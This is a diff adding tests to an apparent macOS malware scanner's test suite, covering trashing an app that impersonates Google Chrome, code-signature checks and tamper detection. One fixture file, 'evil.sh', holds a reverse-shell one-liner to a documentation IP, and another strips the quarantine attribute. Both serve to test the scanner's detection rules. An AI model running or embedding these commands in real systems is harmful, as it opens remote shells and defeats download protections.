@@ -7,6 +7,8 @@ const { execFileSync } = require('child_process');
 const H = require('./helpers.js');
 const { EICAR, zip, machO } = require('./scan-fixtures.js');
 
+// one home for the scanner and the Trash code it reuses, so "Move to Trash" can be tested
+const BASE = H.tempDir('scanhome'); process.env.DEVMON_SEC_HOME = BASE; process.env.DEVMON_DISK_HOME = BASE;
 const S = H.loadServer('scan');
 const HOME = process.env.DEVMON_SEC_HOME;
 const DL = path.join(HOME, 'Downloads');
@@ -176,4 +178,55 @@ test('a coding-agent action the guard catches is kept in the incident log', () =
   const inc = S.incidentsView().items.find((i) => i.source === 'agent-guard');
   assert.ok(inc);
   assert.strictEqual(inc.category, 'agent');
+});
+
+test('an app pretending to be another can be moved to the Trash, and its incident is closed', async () => {
+  freshDownloads({ 'Google Chrome.app/Contents/MacOS/Google Chrome': machO('x') });
+  Object.assign(S._scanHooks, { platform: 'darwin', xattr: async () => null, codesign: async () => 'x: code object is not signed at all', verify: async () => ({ ok: true }) });
+  await scan('downloads');
+  const inc = S.incidentsView().items.find((i) => i.rule === 'Impersonates_Known_App' && i.status === 'open');
+  assert.strictEqual(inc.path, path.join(DL, 'Google Chrome.app'));
+  const r = await S.trashScanItem(inc.id);
+  assert.ok(r.ok, r.msg);
+  assert.ok(!fs.existsSync(path.join(DL, 'Google Chrome.app')));
+  assert.ok(fs.readdirSync(process.env.DEVMON_TRASH).some((n) => n.startsWith('Google Chrome')));
+  assert.strictEqual(S.incidentsView().items.find((i) => i.id === inc.id).status, 'resolved');
+  assert.ok(!(await S.trashScanItem(inc.id)).ok, 'only open incidents');
+});
+
+test("files inside a validly signed app are judged as part of it: its parts aren't 'unsigned', and weak rule hits are dropped", async () => {
+  freshDownloads({
+    'Good.app/Contents/MacOS/Good': machO('x'),
+    'Good.app/Contents/Frameworks/Crash.framework/Resources/Inspector': machO('y'),
+    'Good.app/Contents/Resources/install.sh': '#!/bin/sh\nxattr -d com.apple.quarantine "$1"\n',
+    'Good.app/Contents/Resources/evil.sh': '#!/bin/bash\nbash -i >& /dev/tcp/198.51.100.7/4444 0>&1\n',
+  });
+  let codesigned = 0;
+  Object.assign(S._scanHooks, {
+    platform: 'darwin', xattr: async () => '0083;65f1a2b3;Safari;ABC',
+    codesign: async (f) => { codesigned++; return f.endsWith('Good.app') ? 'Executable=x\nAuthority=Developer ID Application: Good Corp (GOOD123456)\nTeamIdentifier=GOOD123456\n' : 'x: code object is not signed at all'; },
+    verify: async () => ({ ok: true }),
+  });
+  const v = await scan('downloads');
+  assert.ok(!found(v).some((x) => /Unsigned_Downloaded_Program|Quarantine_Flag_Removed/.test(x)), JSON.stringify(found(v)));
+  const rs = v.found.find((f) => f.rule === 'Reverse_Shell');
+  assert.ok(rs, 'strong rules still report');
+  assert.match(rs.evidence.join(' '), /Good Corp/);
+  assert.strictEqual(codesigned, 1, 'the app is checked once');
+});
+
+test('an unsigned downloaded app is reported once, for the app, not for every file in it', async () => {
+  freshDownloads({ 'Bad.app/Contents/MacOS/Bad': machO('x'), 'Bad.app/Contents/Frameworks/x.dylib': machO('y'), 'Bad.app/Contents/Resources/helper': machO('z') });
+  Object.assign(S._scanHooks, { platform: 'darwin', xattr: async () => '0083;65f1a2b3;Safari;ABC', codesign: async () => 'x: code object is not signed at all', verify: async () => ({ ok: false, err: 'not signed' }) });
+  const v = await scan('downloads');
+  const u = v.found.filter((f) => f.rule === 'Unsigned_Downloaded_Program');
+  assert.strictEqual(u.length, 1);
+  assert.strictEqual(u[0].path, path.join(DL, 'Bad.app'));
+});
+
+test('a signed app whose seal is broken is reported as changed after signing', async () => {
+  freshDownloads({ 'Tampered.app/Contents/MacOS/T': machO('x') });
+  Object.assign(S._scanHooks, { platform: 'darwin', xattr: async () => null, codesign: async () => 'Executable=x\nAuthority=Developer ID Application: Good Corp (GOOD123456)\nTeamIdentifier=GOOD123456\n', verify: async () => ({ ok: false, err: 'Tampered.app: a sealed resource is missing or invalid' }) });
+  const v = await scan('downloads');
+  assert.ok(v.found.some((f) => f.rule === 'Signature_Broken' && f.path === path.join(DL, 'Tampered.app')));
 });
